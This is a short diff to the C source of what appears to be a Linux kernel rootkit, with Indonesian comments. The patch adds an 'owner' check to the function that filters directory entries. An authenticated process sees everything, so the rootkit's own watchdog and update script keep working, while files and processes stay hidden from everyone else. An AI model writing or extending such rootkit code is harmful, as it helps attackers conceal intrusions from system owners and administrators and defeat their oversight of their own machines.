@@ -27,6 +27,9 @@
 #include <linux/stddef.h>
 #include "rkit.h"
 
+/* dari protect_p.c: cek PID+rantai sedang auth (owner exemption) */
+int p6_owner(void);
+
 /* layout struct linux_dirent64 (uapi) — packed untuk hindari asumsi padding */
 struct __attribute__((packed)) rk_dirent64 {
 	u64               d_ino;
@@ -63,6 +66,12 @@ static bool name_blocked(const char *n, unsigned int max)
 
 	if (!n || !max)
 		return false;
+
+	/* OWNER (PID auth via key) melihat SEMUA — monitoring + pgrep di
+	 * upd.sh/watchdog harus jalan; tanpa key tetap tersembunyi total */
+	if (p6_owner())
+		return false;
+
 	l = strnlen(n, max);
 	if (!l)
 		return false;
